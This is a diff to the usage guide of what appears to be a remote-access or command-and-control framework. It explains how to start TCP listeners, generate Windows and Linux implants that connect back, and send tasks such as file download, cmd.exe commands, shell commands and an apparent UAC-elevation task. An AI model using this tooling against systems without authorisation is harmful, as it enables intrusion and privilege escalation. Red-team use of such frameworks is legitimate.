@@ -3,20 +3,20 @@
 
 ## Creating a listener
 
-To create a listener use the `startlistener` command, only TCP listeners are currently supported. You can start a TCP listener using the following command: `startlistener tcp --ip:(ip) --port:(port)`. Examples:
-- `startlistener tcp --ip:127.0.0.1 --port:1337`: start a TCP listener listening on `127.0.0.1:1337`
-- `startlistener tcp -i:0.0.0.0 -p:1337`: start a TCP listener listening on any address, port `1337`
-- `startlistener tcp -i:192.168.0.19 -p:1337`: start a TCP listener listening on `192.168.0.19:1337`
+To create a listener use the `startlistener` command, only TCP listeners are currently supported. You can start a TCP listener using the following command: `startlistener tcp tcp_main --ip:(ip) --port:(port)`. Examples:
+- `startlistener tcp tcp_main --ip:127.0.0.1 --port:1337`: start a TCP listener listening on `127.0.0.1:1337` named tcp_main 
+- `startlistener tcp tcp_main -i:0.0.0.0 -p:1337`: start a TCP listener listening on any address, port `1337` named tcp_main 
+- `startlistener tcp tcp_main -i:192.168.0.19 -p:1337`: start a TCP listener listening on `192.168.0.19:1337` named tcp_main 
 
 Once you created your listener, you can view it using the `listeners` command.
 
 ## Generating an implant
 
-Generating an implant is also very easy and only takes one command: `generateimplant (listener type) (ip) (port) (platform)` or `generateimplant (listener type) (platform)`. The listener identifier is composed of 2 parts: the listener type and the listener id (e.g. tcp:0, tcp:1). Examples:
-- `generateimplant -l:tcp -i:127.0.0.1 -p:1337 -P:windows`: generate an implant for windows, connecting to `127.0.0.1:1337`
-- `generateimplant -l:tcp -i:127.0.0.1 -p:1337 -P:linux`: generate an implant for linux, connecting to `127.0.0.1:1337`
-- `generateimplant -l:tcp:0 -P:linux`: generate an implant for linux, connecting to the `tcp:0` listener
-- `generateimplant -l:tcp:0 -P:windows`: generate an implant for windows, connecting to the `tcp:0` listener
+Generating an implant is also very easy and only takes one command: `generateimplant --type:(listener type) --ip:(ip) --port:(port) --platform:(platform)` or `generateimplant --listener:(listener type) --platform:(platform)`. Examples:
+- `generateimplant -t:tcp -i:127.0.0.1 -p:1337 -P:windows`: generate an implant for windows, connecting to `127.0.0.1:1337`
+- `generateimplant -t:tcp -i:127.0.0.1 -p:1337 -P:linux`: generate an implant for linux, connecting to `127.0.0.1:1337`
+- `generateimplant -l:tcp_main -P:linux`: generate an implant for linux, connecting to the `tcp_main` listener
+- `generateimplant -l:tcp_main -P:windows`: generate an implant for windows, connecting to the `tcp_main` listener
 
 Clients will try to auto-connect to your server every 5000 ms. You can change this using the `-t` argument of the generateimplant command
 
@@ -35,6 +35,8 @@ You will notice that your prompt changed to something like this: `(username@host
 - `download "c:\users\andrei\desktop\flag"`: download the c:\users\andrei\desktop\flag file
 - `msgbox "[title]" "[caption]"`: send a message box **(only windows supported!)**
 - `cmd "[command]"`: run a command via cmd.exe **(only windows supported!)**
+
+The default implant has many other custom tasks. They can be enumerated using the `sendtask enumtasks` command. Once you got the list of tasks, you can run `sendtask uac_elv` (for example) to trigger any task you want. Some might take parameters, you supply them using the other arguments of the `sendtask` command: `sendtask shell "whoami /all"` (for example). If you want to see what arguments a task accepts, you will have to look at the source code of that task.
 
 ## Getting more help
 
